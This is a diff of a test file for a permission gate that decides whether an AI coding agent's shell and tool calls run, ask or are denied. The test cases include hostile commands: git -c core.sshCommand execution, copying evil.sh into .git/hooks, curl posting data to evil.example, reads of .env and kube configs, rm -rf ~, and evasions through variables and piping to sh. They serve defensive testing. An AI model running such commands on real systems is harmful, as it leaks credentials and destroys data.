@@ -9,26 +9,10 @@ import {
   evaluatePermission,
   type EvaluatePermissionInput,
 } from "@dranz-oss/handoff";
-import {
-  ATTACK_DESTRUCTIVE,
-  ATTACK_NOT_A_READ,
-  ATTACK_OUTSIDE,
-  CHANGES_RULES,
-  FULL_AUTO_WORK,
-  FULL_LEAKS,
-  makeCheckout,
-  NO_SECRETS,
-  NOT_READ,
-  PLAIN_READS,
-  PUBLISHES,
-  PUBLISHES_NOTHING,
-  READ_IN_TWO_WAYS,
-  SCOPED_LEAKS,
-  SENDS_AWAY,
-  SHOWS_SECRETS,
-} from "./gate-cases.js";
+import { checkCommand } from "../src/command-check.js";
+import * as cases from "./gate-cases.js";
 
-const { base, root } = makeCheckout();
+const { base, root } = cases.makeCheckout();
 afterAll(() => fs.rmSync(base, { recursive: true, force: true }));
 
 type Mode = EvaluatePermissionInput["mode"];
@@ -39,71 +23,83 @@ function decide(mode: Mode, call: Partial<EvaluatePermissionInput>) {
     projectPath: root,
     branch: "main",
     toolName: "run_shell",
+    // The lines below are for bash. Without this, a command on Windows is read as cmd.exe reads it.
+    shell: "posix",
     grants: [],
     ...call,
   });
 }
 const shell = (mode: Mode, command: string) => decide(mode, { command }).decision;
 
+/** `*` allowed everything on this branch before. That answers no question about deleting, publishing or keys. */
+const everything = (["shell", "network"] as const).map((toolKind) => ({ id: toolKind, projectId: "p", branch: "main", toolKind, scopePattern: "*", duration: "for_project" as const, createdAt: "x" }));
+/** Ask first, Auto, Auto in a sandbox, Full access, Full access in a sandbox. */
+const inEveryMode = (command: string, more: Partial<EvaluatePermissionInput> = {}) =>
+  ([["ask"], ["scoped_auto"], ["scoped_auto", true], ["full_auto"], ["full_auto", true]] as Array<[Mode, true?]>).map(([mode, wallEnforced = false]) => decide(mode, { command, wallEnforced, ...more }).decision);
+
+const MUST_STILL_ASK = [...cases.ATTACK_DESTRUCTIVE, ...cases.HIDES_IT, ...cases.PUBLISHES, ...cases.READS_KEYS, ...cases.SHOWS_SECRETS, ...cases.SENDS_AWAY, ...cases.CHANGES_RULES];
+const RUNS_IN_A_SANDBOX = [...cases.ATTACK_OUTSIDE, ...cases.ATTACK_NOT_A_READ, ...cases.READ_IN_TWO_WAYS, ...cases.NOT_READ, ...cases.SANDBOX_HOLDS];
+
 describe("shell commands", () => {
-  const always = [...FULL_LEAKS, ...ATTACK_OUTSIDE, ...ATTACK_DESTRUCTIVE, ...READ_IN_TWO_WAYS, ...NOT_READ, ...SHOWS_SECRETS, ...SENDS_AWAY, ...CHANGES_RULES];
-  for (const mode of ["ask", "scoped_auto", "full_auto"] as const) {
-    it.each(always)(`${mode} asks: %s`, (command) => expect(shell(mode, command)).toBe("ask"));
-  }
-  for (const mode of ["ask", "scoped_auto"] as const) {
-    it.each([...SCOPED_LEAKS, ...ATTACK_NOT_A_READ])(`${mode} asks: %s`, (command) => expect(shell(mode, command)).toBe("ask"));
-  }
-  for (const mode of ["ask", "scoped_auto", "full_auto"] as const) {
-    // Plain single-command & pipe reads without brace expansion run in every mode.
-    it.each(PLAIN_READS.filter((c) => !c.includes("{")))(`${mode} allows: %s`, (command) => expect(decide(mode, { command })).toMatchObject({ decision: "allow" }));
-  }
-  it.each([...FULL_AUTO_WORK.filter((c) => !c.includes("/etc/hosts")), ...NO_SECRETS])("walled scoped_auto & full_auto allow: %s", (command) => {
-    expect(decide("scoped_auto", { command, wallEnforced: true })).toMatchObject({ decision: "allow" });
-    expect(decide("full_auto", { command, wallEnforced: true })).toMatchObject({ decision: "allow" });
-  });
-  it("no wall, no free pass: non-read commands ask in scoped_auto and full_auto when wallEnforced is false", () => {
-    for (const command of ["npm test", "pnpm build && pnpm test", "node scripts/build.mjs"]) {
-      expect(decide("scoped_auto", { command, wallEnforced: false }).decision, command).toBe("ask");
-      expect(decide("full_auto", { command, wallEnforced: false }).decision, command).toBe("ask");
-    }
-  });
+  it.each(MUST_STILL_ASK)("asks in Auto, in a sandbox too: %s", (command) => expect(inEveryMode(command, { grants: everything })).toEqual(["ask", "ask", "ask", "allow", "allow"]));
+  it.each(RUNS_IN_A_SANDBOX)("runs in Auto only in a sandbox: %s", (command) => expect(inEveryMode(command)).toEqual(["ask", "ask", "allow", "allow", "allow"]));
+  it.each(cases.WIPES)("asks even in Full access: %s", (command) => expect(inEveryMode(command, { grants: everything })).toEqual(Array(5).fill("ask")));
+  // Without brace expansion, which only Auto in a sandbox and Full access run.
+  it.each(cases.PLAIN_READS.filter((c) => !c.includes("{")))("runs in every mode: %s", (command) => expect(inEveryMode(command)).toEqual(Array(5).fill("allow")));
+  it.each([...cases.FULL_AUTO_WORK, ...cases.NO_SECRETS, ...cases.PUBLISHES_NOTHING])("Auto in a sandbox and Full access run: %s", (command) => expect(inEveryMode(command).slice(2)).toEqual(Array(3).fill("allow")));
   it("reads or refuses: brace >256, PowerShell provider, search denyPaths, control files, 70-hop symlink, shell requireApprovalPatterns", () => {
     // Huge brace expansion fails closed cleanly without OOM
     const huge = Array.from({ length: 12 }, () => "{a,b}").join("");
     expect(decide("ask", { command: `cat ${huge}` }).decision).toBe("ask");
-    expect(decide("full_auto", { command: `cat ${huge}`, wallEnforced: false }).decision).toBe("ask");
+    expect(decide("scoped_auto", { command: `cat ${huge}` }).decision).toBe("ask");
     // PowerShell provider escape
-    expect(decide("full_auto", { command: "Get-Content Microsoft.PowerShell.Core\\FileSystem::C:\\Windows\\win.ini", shell: "powershell", wallEnforced: true }).decision).toBe("ask");
+    expect(decide("scoped_auto", { command: "Get-Content Microsoft.PowerShell.Core\\FileSystem::C:\\Windows\\win.ini", shell: "powershell" }).decision).toBe("ask");
     // Recursive search with denyPaths fails closed statically when unwalled
     const denyPol = { version: 1 as const, denyPaths: ["private/**"], denyPatterns: [], requireApprovalPatterns: [], allowReadPatterns: [] };
     expect(decide("full_auto", { command: "rg --glob '!private' --glob 'private/**' secret .", repoPolicy: denyPol, wallEnforced: false }).decision).toBe("deny");
     expect(decide("full_auto", { command: "grep -rn --exclude='private/*' secret .", repoPolicy: denyPol, wallEnforced: false }).decision).toBe("deny");
-    // Control file writes (.dranzpolicy.json, .git/hooks, .vscode/mcp.json) always ask
+    // Control file writes (.dranzpolicy.json, .git/hooks, .vscode/mcp.json) ask in Auto
     for (const cmd of ["cp -- --exclude .dranzpolicy.json", "cp -ft .git/hooks evil.sh", "eslint -o .vscode/mcp.json src/a.ts"]) {
-      expect(decide("full_auto", { command: cmd, wallEnforced: true }).decision, cmd).toBe("ask");
+      expect(decide("scoped_auto", { command: cmd, wallEnforced: true }).decision, cmd).toBe("ask");
     }
-    // Shell write commands targeting requireApprovalPatterns ask even in walled full_auto
+    // Shell write commands targeting requireApprovalPatterns ask even in Full access
     const approvalPol = { version: 1 as const, denyPaths: [], denyPatterns: [], requireApprovalPatterns: ["src/**"], allowReadPatterns: [] };
     for (const cmd of ["touch ./src/a.ts", "echo hi > src/a.ts", "cd src && touch new.ts"]) {
-      expect(decide("full_auto", { command: cmd, repoPolicy: approvalPol, wallEnforced: true }).decision, cmd).toBe("ask");
+      expect(decide("full_auto", { command: cmd, repoPolicy: approvalPol }).decision, cmd).toBe("ask");
     }
   });
-  it.each(ATTACK_DESTRUCTIVE)("is labelled destructive: %s", (command) =>
-    expect(decide("full_auto", { command }).destructive).toBe(true),
+  describe.each(["cmd", "powershell"] as const)("on Windows, in %s and without a sandbox", (windowsShell) => {
+    // For cmd these only hold text or the name of a file in the folder: `$`, a backtick, `'` and `#` mean nothing there.
+    const TEXT_FOR_CMD = [
+      "cat $HOME/notes.txt", 'cat "${HOME}/notes.txt"', "cat $SECRET_FILE", 'head "`echo /etc/passwd`"', "cat 'unterminated", 'echo "${X:-1}" `rm -r src`',
+      "echo $API_KEY", 'echo "key: ${STRIPE_SECRET_KEY}"', "echo `ls`", "ls src # ; touch x",
+    ];
+    it.each([...new Set([...MUST_STILL_ASK, ...RUNS_IN_A_SANDBOX])].filter((command) => !cases.READ_IN_TWO_WAYS.includes(command) && (windowsShell !== "cmd" || !TEXT_FOR_CMD.includes(command))))("asks, except in Full access: %s", (command) => {
+      for (const mode of ["ask", "scoped_auto"] as const) expect(decide(mode, { command, shell: windowsShell }).decision, mode).toBe("ask");
+      expect(decide("full_auto", { command, shell: windowsShell }).decision).toBe("allow");
+    });
+    it("does not take the end of a find command for the whole drive", () => {
+      const removes = (command: string) => checkCommand(command, root, undefined, windowsShell).removes;
+      expect(removes("find . -name '*.ts' -execdir unlink {} \\;")).not.toContain("\\");
+      for (const command of ["rm -rf \\", "find . -exec rm -rf \\ x \\;"]) expect(removes(command), command).toContain("\\");
+    });
+  });
+  it.each(cases.ATTACK_DESTRUCTIVE)("is labelled destructive: %s", (command) =>
+    expect(decide("scoped_auto", { command }).destructive).toBe(true),
   );
 
   it("accepts absolute paths inside the checkout under either macOS spelling", () => {
-    expect(shell("scoped_auto", `cat ${root}/src/a.ts`)).toBe("allow");
-    expect(shell("scoped_auto", `cat ${fs.realpathSync(root)}/src/a.ts`)).toBe("allow");
-    expect(shell("scoped_auto", `git -C ${root} status`)).toBe("allow");
-    expect(shell("scoped_auto", `cat ${root}-other/a.ts`)).toBe("ask");
+    expect(shell("scoped_auto", `cat "${root}/src/a.ts"`)).toBe("allow");
+    expect(shell("scoped_auto", `cat "${fs.realpathSync(root)}/src/a.ts"`)).toBe("allow");
+    expect(shell("scoped_auto", `git -C "${root}" status`)).toBe("allow");
+    expect(shell("scoped_auto", `cat "${root}-other/a.ts"`)).toBe("ask");
   });
 
   it("finds credential files behind globs and quotes", () => {
     fs.writeFileSync(path.join(root, ".env"), "K=1\n");
     fs.symlinkSync(".env", path.join(root, "notes.txt"));
-    for (const command of ["cat .en?", "cat .e''nv", "cat notes.txt", "git show HEAD:.env"]) {
-      expect(shell("full_auto", command), command).toBe("ask");
+    for (const command of ["cat .en?", "cat .en*", "cat .e''nv", "cat notes.txt", "git show HEAD:.env"]) {
+      expect(inEveryMode(command).slice(0, 4), command).toEqual(["ask", "ask", "ask", "allow"]);
     }
   });
 
@@ -126,11 +122,11 @@ describe("shell commands", () => {
         fs.mkdirSync(path.dirname(full), { recursive: true });
         fs.writeFileSync(full, "SECRET_KEY=fake\n");
       }
-      const askIn = (mode: Mode, command: string) =>
-        evaluatePermission({ mode, privacyTier: "team_subscriptions", projectPath: repo, branch: "main", toolName: "Bash", grants: [], repoPolicy: null, command }).decision;
+      const askIn = (mode: Mode, command: string, wallEnforced = mode !== "ask") =>
+        evaluatePermission({ mode, privacyTier: "team_subscriptions", projectPath: repo, branch: "main", toolName: "Bash", shell: "posix", grants: [], repoPolicy: null, command, wallEnforced }).decision;
       for (const file of secrets) {
         expect(askIn("ask", `cat ${file}`), file).toBe("ask");
-        expect(askIn("full_auto", `cat ${file}`), file).toBe("ask");
+        expect(askIn("scoped_auto", `cat ${file}`), file).toBe("ask");
         expect(
           evaluatePermission({ mode: "ask", privacyTier: "team_subscriptions", projectPath: repo, branch: "main", toolName: "Read", targetPath: path.join(repo, file), grants: [], repoPolicy: null }).decision,
           `Read ${file}`,
@@ -141,11 +137,17 @@ describe("shell commands", () => {
       expect(askIn("ask", "grep -rn x src")).toBe("allow");
       expect(askIn("ask", "grep -rn --include='*.ts' x .")).toBe("allow");
       expect(askIn("ask", "rg x src")).toBe("allow");
-      // Recursive readers and tool globs reaching secret files must ask in all modes.
+      // Recursive readers and tool globs reaching secret files must ask in Auto in a sandbox too.
       for (const command of ["grep -r SECRET .", "grep -rn SECRET", "rg SECRET -g '.en*'", "rg SECRET -g '.env*'", "rg SECRET", "rg --hidden SECRET"]) {
         expect(askIn("ask", command), command).toBe("ask");
-        expect(askIn("full_auto", command), command).toBe("ask");
+        expect(askIn("scoped_auto", command), command).toBe("ask");
       }
+      // Also when the key lies far down.
+      const deep = path.join(repo, "src/1/2/3/4/5/6/7/8/9/10");
+      fs.mkdirSync(deep, { recursive: true });
+      fs.writeFileSync(path.join(deep, "server.pem"), "KEY");
+      expect(askIn("ask", "grep -rn x src")).toBe("ask");
+      fs.rmSync(path.join(repo, "src/1"), { recursive: true });
       // Static git checks: clean reads allow without running git, while sensitive pathspecs, blob/tree SHAs, and `--output` ask.
       const g = (...a: string[]) => execFileSync("git", ["-C", repo, "-c", "user.name=t", "-c", "user.email=t@t", ...a], { stdio: "ignore" });
       g("init", "-q", "-b", "main");
@@ -174,21 +176,21 @@ describe("shell commands", () => {
         "git show HEAD --output .dranzpolicy.json",
       ]) {
         expect(askIn("ask", command), command).toBe("ask");
-        expect(askIn("full_auto", command), command).toBe("ask");
+        expect(askIn("scoped_auto", command), command).toBe("ask");
       }
       expect(fs.readFileSync(policyPath, "utf8")).toBe(policyOriginal);
       expect(fs.readFileSync(gitConfigPath, "utf8")).toBe(gitConfigOriginal);
 
-      // `git show <blob-sha>` (and `--stat` / `-s` / tree SHA) must ask in ask & full_auto statically, while clean commit stays allowed.
+      // `git show <blob-sha>` (and `--stat` / `-s` / tree SHA) must ask in Ask first and Auto statically, while clean commit stays allowed.
       const envBlob = execFileSync("git", ["-C", repo, "ls-files", "-s", ".env"], { encoding: "utf8" }).trim().split(/\s+/)[1]!;
       const treeSha = execFileSync("git", ["-C", repo, "rev-parse", "HEAD^{tree}"], { encoding: "utf8" }).trim();
       for (const command of [`git show ${envBlob}`, `git show --stat ${envBlob}`, `git show -s ${envBlob}`, `git show ${treeSha}`]) {
         expect(askIn("ask", command), command).toBe("ask");
-        expect(askIn("full_auto", command), command).toBe("ask");
+        expect(askIn("scoped_auto", command, false), command).toBe("ask");
       }
       expect(askIn("ask", "git show HEAD~1")).toBe("allow");
 
-      // P0 #4: `git show <rev>:<sensitive-path>` and `git cat-file -p HEAD:<sensitive-path>` must ask in ask & full_auto.
+      // P0 #4: `git show <rev>:<sensitive-path>` and `git cat-file -p HEAD:<sensitive-path>` must ask in Ask first and Auto.
       for (const command of [
         "git show HEAD:.docker/config.json",
         "git show HEAD:.kube/config",
@@ -200,7 +202,7 @@ describe("shell commands", () => {
         "git cat-file -p HEAD:secrets/api.txt",
       ]) {
         expect(askIn("ask", command), command).toBe("ask");
-        expect(askIn("full_auto", command), command).toBe("ask");
+        expect(askIn("scoped_auto", command), command).toBe("ask");
       }
       expect(askIn("ask", "git show HEAD:src/app.ts")).toBe("allow");
     } finally {
@@ -242,7 +244,7 @@ describe("shell commands", () => {
     }
   });
 
-  it("asks in Full Auto on git -c command-executing config options even with --dry-run", () => {
+  it("without a sandbox asks on git -c command-executing config options even with --dry-run", () => {
     for (const command of [
       "git -c core.sshCommand='touch /tmp/x' fetch --dry-run",
       "git -c core.fsmonitor=./evil status",
@@ -257,9 +259,9 @@ describe("shell commands", () => {
       "git -ccore.sshCommand=id push --dry-run",
       "git --config-env=core.sshCommand=X fetch --dry-run",
     ]) {
-      expect(shell("full_auto", command), command).toBe("ask");
+      expect(shell("scoped_auto", command), command).toBe("ask");
     }
-    expect(decide("full_auto", { command: "git -c user.name=t -c user.email=t@e.x commit -m ok", wallEnforced: true }).decision).toBe("allow");
+    expect(decide("scoped_auto", { command: "git -c user.name=t -c user.email=t@e.x commit -m ok", wallEnforced: true }).decision).toBe("allow");
   });
 
   it("blocks glob option-injection across commands while allowing explicit -- or non-leading globs", () => {
@@ -274,14 +276,14 @@ describe("shell commands", () => {
       fs.writeFileSync(path.join(repo, "sub/-delete"), "b\n");
       fs.writeFileSync(path.join(repo, "sub/a.ts"), "foo\n");
       const askIn = (mode: Mode, command: string) =>
-        evaluatePermission({ mode, privacyTier: "team_subscriptions", projectPath: repo, branch: "main", toolName: "Bash", grants: [], repoPolicy: null, command }).decision;
+        evaluatePermission({ mode, privacyTier: "team_subscriptions", projectPath: repo, branch: "main", toolName: "Bash", shell: "posix", grants: [], repoPolicy: null, command }).decision;
       for (const command of [
         "rg foo **", "rg foo **/*.ts", "rg foo *", "rg foo -g *",
         "git log **", "git diff **", "git show **",
         "cd sub && find . -name *", "cat **/*.ts", "head -n *", "sort *", "tar cf a.tar *",
       ]) {
         expect(askIn("ask", command), command).toBe("ask");
-        expect(askIn("full_auto", command), command).toBe("ask");
+        expect(askIn("scoped_auto", command), command).toBe("ask");
       }
       expect(askIn("ask", "rg foo sub/*.ts")).toBe("allow");
       expect(askIn("ask", "rg foo -- **/*.ts")).toBe("allow");
@@ -290,9 +292,9 @@ describe("shell commands", () => {
     }
   });
 
-  it("asks before git push in Full Auto unless explicitly granted", () => {
+  it("asks before git push in Auto in a sandbox", () => {
     for (const command of ["git push", "git push origin feature", "git push -u origin feature", "git -c x=y push"]) {
-      expect(shell("full_auto", command), command).toBe("ask");
+      expect(inEveryMode(command), command).toEqual(["ask", "ask", "ask", "allow", "allow"]);
     }
   });
 
@@ -314,22 +316,31 @@ describe("structured tools", () => {
   });
 
   it.each(["Read", "Write", "Edit", "MultiEdit", "NotebookEdit", "Glob", "Grep", "read_file", "write_file", "apply_patch"])(
-    "%s asks outside the checkout and runs inside it",
+    "%s asks outside the checkout in Auto, and not in Full access",
     (toolName) => {
       for (const targetPath of ["../secret.txt", "/etc/passwd", "~/x", "out-link/secret.txt", "src/leaked", "dangling", "dir-link/../secret.txt"]) {
-        expect(decide("full_auto", { toolName, targetPath }).decision, targetPath).toBe("ask");
+        for (const wallEnforced of [false, true]) expect(decide("scoped_auto", { toolName, targetPath, wallEnforced }).decision, targetPath).toBe("ask");
+        expect(decide("full_auto", { toolName, targetPath }).decision, targetPath).toBe("allow");
       }
       expect(decide("scoped_auto", { toolName, targetPath: inside }).decision).toBe("allow");
       expect(decide("scoped_auto", { toolName, targetPath: inside, targetPaths: ["../secret.txt"] }).decision).toBe("ask");
     },
   );
 
-  it("asks when a tool is unknown, destructive, or hides its target", () => {
-    for (const toolName of ["communicate", "mystery", "delete_file", "mcp__db__drop_table", "DeleteFile", "Read", "Write", "Bash"]) {
-      expect(decide("full_auto", { toolName }).decision, toolName).toBe("ask");
+  it("asks in Auto when a tool is unknown, destructive, a tool server or hides its target, and not in Full access", () => {
+    for (const toolName of ["communicate", "mystery", "delete_file", "mcp__db__drop_table", "mcp__docs__search", "mcp_tool_call", "http_request", "DeleteFile", "Read", "Write", "Bash"]) {
+      expect(decide("scoped_auto", { toolName, wallEnforced: true }).decision, toolName).toBe("ask");
+      expect(decide("full_auto", { toolName }).decision, toolName).toBe("allow");
     }
-    expect(decide("full_auto", { toolName: "mcp__docs__search" }).decision).toBe("allow");
-    expect(decide("scoped_auto", { toolName: "mcp__docs__search" }).decision).toBe("ask");
+    expect(decide("full_auto", { toolName: "delete_file", targetPath: "~" }).decision).toBe("ask");
+  });
+
+  it("looks things up on the web in Auto, unless the chat stays on this computer", () => {
+    for (const toolName of ["WebFetch", "WebSearch", "web_search", "fetch"]) {
+      expect((["ask", "scoped_auto", "full_auto"] as const).map((mode) => decide(mode, { toolName }).decision), toolName).toEqual(["ask", "allow", "allow"]);
+      for (const mode of ["scoped_auto", "full_auto"] as const) expect(decide(mode, { toolName, privacyTier: "strict_local" }).decision, toolName).toBe("ask");
+    }
+    for (const command of ["curl https://example.com", "git push", "npm install x"]) expect(decide("full_auto", { command, privacyTier: "strict_local" }).decision, command).toBe("ask");
   });
 
   it("asks before an edit that would change what later runs without asking", () => {
@@ -358,6 +369,14 @@ describe("grants and repo policy", () => {
     }
   });
 
+  it("applies the rules in Full access to what only shows once it runs", () => {
+    const repoPolicy = { denyPatterns: ["git push"], denyPaths: ["private/**"], allowReadPatterns: [], requireApprovalPatterns: ["kubectl", "infra/**"] };
+    const full = (command: string) => decide("full_auto", { command, repoPolicy }).decision;
+    for (const command of ["C=push; git $C", "G=git; $G push", "echo 'git push' | sh", "alias p='git push'; p", "D=private; cat $D/a", "cat $(echo private)/a"]) expect(full(command), command).toBe("deny");
+    for (const command of ["K=kubectl; $K get pods", "touch infra/x", "D=infra; touch $D/x"]) expect(full(command), command).toBe("ask");
+    for (const command of ["git commit -am push", "for f in src/*; do echo $f; done"]) expect(full(command), command).toBe("allow");
+  });
+
   it("applies deny rules to lines it cannot read", () => {
     const repoPolicy = { denyPatterns: ["npm publish"], denyPaths: ["private/**", "conf/prod/**", "keys/a.pem"], allowReadPatterns: [], requireApprovalPatterns: [] };
     for (const command of [
@@ -366,19 +385,12 @@ describe("grants and repo policy", () => {
     ]) {
       expect(decide("full_auto", { command, repoPolicy }).decision, command).toBe("deny");
     }
-    expect(decide("full_auto", { command: "for f in src/*; do cat $f; done", repoPolicy }).decision).toBe("ask");
   });
 });
 
-describe("publishing", () => {
-  it.each(PUBLISHES)("asks in every mode, whatever was allowed before: %s", (command) => {
-    const grants = (["shell", "network"] as const).map((toolKind) => ({ id: toolKind, projectId: "p", branch: "main", toolKind, scopePattern: "*", duration: "for_project" as const, createdAt: "x" }));
-    for (const mode of ["ask", "scoped_auto", "full_auto"] as const) expect(decide(mode, { command, grants }).decision, mode).toBe("ask");
-  });
-  it.each(PUBLISHES_NOTHING)("runs in walled Full Auto: %s", (command) => expect(decide("full_auto", { command, wallEnforced: true })).toMatchObject({ decision: "allow" }));
-  it("says why, and which rule", () => {
-    expect(decide("full_auto", { command: "npm publish" })).toMatchObject({ matchedRule: "built_in:publish", risk: "critical", destructive: false, reason: "Publishes something other people get. It cannot be taken back." });
-  });
+it("says why it asks, and which rule", () => {
+  expect(decide("scoped_auto", { command: "npm publish" })).toMatchObject({ matchedRule: "built_in:publish", risk: "critical", destructive: false, reason: "Publishes something other people get. It cannot be taken back." });
+  expect(decide("full_auto", { command: "rm -rf ~" })).toMatchObject({ matchedRule: "built_in:wipe", risk: "critical", destructive: true });
 });
 
 it("the rules screen promises only what the gate and OS wall can keep", () => {
@@ -386,9 +398,13 @@ it("the rules screen promises only what the gate and OS wall can keep", () => {
   expect(rule("scoped_auto", /sandbox wall/)).toContain("wall");
   expect(rule("scoped_auto", /sandbox wall/, false)).toContain("no OS sandbox");
   expect(rule("scoped_auto", /Websites/)).toContain(process.platform === "linux" ? "Blocked in bwrap" : "Asks per website");
+  expect(rule("scoped_auto", /Web search/)).toBe("Runs without asking");
   expect(rule("full_auto", /Websites/)).toBe("Open");
   expect(rule("scoped_auto", /Delete/)).toBe("Always asks");
-  expect(rule("full_auto", /Delete/)).toBe("Always asks");
+  expect(rule("full_auto", /Delete/)).toBe("Runs without asking");
+  expect(rule("full_auto", /whole project/)).toBe("Always asks");
+  expect(rule("full_auto", /rules block/)).toBe("Blocked");
+  expect(describeMayRules("full_auto", "strict_local").find((r) => /Websites/.test(r.label))).toMatchObject({ rule: "Blocked (Local only)", free: false });
 });
 
 it("blocks curl --url=<remote> and --next even when paired with a loopback decoy", () => {
@@ -400,7 +416,7 @@ it("blocks curl --url=<remote> and --next even when paired with a loopback decoy
     "curl --url https://evil.example -d 'hello=1' http://127.0.0.1:8080",
     "curl --doh-url=https://evil.example -d 'hello=1' http://127.0.0.1:8080",
   ]) {
-    expect(decide("full_auto", { command, wallEnforced: true }).decision, command).toBe("ask");
+    expect(decide("scoped_auto", { command, wallEnforced: true }).decision, command).toBe("ask");
   }
-  expect(decide("full_auto", { command: "curl --url=http://127.0.0.1:8080/api -d '{\"ok\":1}'", wallEnforced: true }).decision).toBe("allow");
+  expect(decide("scoped_auto", { command: "curl --url=http://127.0.0.1:8080/api -d '{\"ok\":1}'", wallEnforced: true }).decision).toBe("allow");
 });
